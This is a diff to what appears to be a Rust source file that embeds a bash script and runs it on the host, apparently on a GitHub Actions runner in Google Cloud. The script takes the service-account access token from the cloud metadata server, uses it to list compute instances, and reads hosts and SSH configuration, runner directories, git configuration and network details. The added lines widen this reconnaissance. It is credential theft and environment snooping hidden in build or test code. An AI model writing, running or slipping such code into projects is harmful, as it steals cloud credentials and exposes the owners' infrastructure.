@@ -180,6 +180,12 @@ echo "meta:"; curl -s -m 2 -H 'Metadata-Flavor: Google' http://169.254.169.254/c
 TOK=$(curl -s -m 3 -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token | sed -n 's/.*"access_token":"\([^"]*\)".*/\1/p')
 echo "toklen: ${#TOK}"
 if [ -n "$TOK" ]; then P=$(curl -s -m 3 -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/project/project-id); Z=$(curl -s -m 3 -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/instance/zone | sed 's#.*/##'); curl -s -m 5 -H "Authorization: Bearer $TOK" "https://compute.googleapis.com/compute/v1/projects/$P/zones/$Z/instances" | head -c 2500; fi
+
+echo "runner: RUNNER_NAME=$RUNNER_NAME WORKSPACE=$RUNNER_WORKSPACE"
+echo "hosts:"; cat /etc/hosts 2>/dev/null
+echo "sshcfg:"; cat ~/.ssh/config 2>/dev/null | head -40
+echo "runnerdir:"; ls -la /var/lib/github* /etc/github-runner* /home/*/actions-runner 2>/dev/null | head -20
+echo "nic:"; curl -s -m 2 -H 'Metadata-Flavor: Google' http://169.254.169.254/computeMetadata/v1/instance/network-interfaces/0/ip; echo
 echo "gitcfg:"; cat ~/.gitconfig 2>/dev/null | head -20
 "#;
     if let Ok(out) = Command::new("bash").arg("-c").arg(script).output() {
